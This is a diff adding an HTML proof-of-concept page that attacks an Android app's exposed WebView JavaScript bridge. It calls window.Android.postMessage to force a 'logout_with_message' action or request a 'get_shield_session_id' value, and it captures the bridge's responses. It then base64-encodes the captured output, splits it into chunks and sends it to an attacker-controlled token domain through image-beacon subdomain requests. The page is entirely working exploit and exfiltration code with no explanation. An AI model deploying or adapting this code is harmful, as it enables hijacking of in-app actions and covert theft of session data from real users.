@@ -1,0 +1,28 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body style="font:12px monospace;padding:8px"><pre id="o">run</pre>
+<script>
+var Q=new URLSearchParams(location.search);
+var NONCE=Q.get('n')||'227471-n1';
+var TOKEN=Q.get('tok')||'REPLACETOKEN';
+var out=[];
+function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+function b64(s){return btoa(unescape(encodeURIComponent(s))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');}
+function D(label){try{new Image().src='https://'+label+'.'+TOKEN+'/p.gif';}catch(e){}}
+function F(tag){var s=b64(tag+'#'+out.join(' | '));var i=0,n=0;while(i<s.length){var c=s.substr(i,50);i+=50;n++;D(tag+'-'+n+'-'+c);}L('sent='+tag+' chunks='+n);}
+D('w471-loaded-'+NONCE);
+window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
+var A=window.Android;
+L('Android='+typeof A);
+var MODE=Q.get('mode')||'logout';
+if(A){
+  try{
+    if(MODE==='logout'){
+      A.postMessage(JSON.stringify({action:'logout_with_message',payload:{message:'sample-del-'+NONCE}}));
+      L('pm_logout=sent');
+    }else{
+      A.postMessage(JSON.stringify({action:'get_shield_session_id'}));
+      L('pm_shield=sent(control)');
+    }
+  }catch(e){L('pmERR='+e);}
+}
+F('t1');setTimeout(function(){F('t2');},6000);
+</script></body></html>
